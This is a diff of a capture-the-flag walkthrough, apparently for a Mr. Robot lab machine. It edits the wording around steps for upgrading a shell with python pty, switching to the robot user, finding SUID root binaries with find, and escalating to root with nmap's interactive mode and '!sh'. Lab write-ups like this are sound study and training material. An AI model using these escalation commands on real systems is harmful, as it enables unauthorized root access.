@@ -84,14 +84,14 @@ outfile.close()
 ##### Do: 
 `python -c 'import pty; pty.spawn("/bin/bash")'`
 
-##### Now you can 
+##### And now retry 
 `su robot`
 
 ##### Cat the file in /home/robot/:
 `822c73956184f694993bede3eb39f959`
-#### and here's the flag
+#### and you have the second flag
 
-## Flag1
+## Flag3
 ##### For the last flag as the hint is nmap i supose we can escalate our privileges using it to get root access:
 `find / -user root -perm -4000 -exec ls -la  {} \;`
 
@@ -111,7 +111,7 @@ outfile.close()
 ##### so by doing:
 `nmap --interactive`
 
-##### we execute commands from nmap which nmap has root privileges
+##### we execute commands from nmap, which nmap has root privileges
 
 ##### do:
 `!sh`
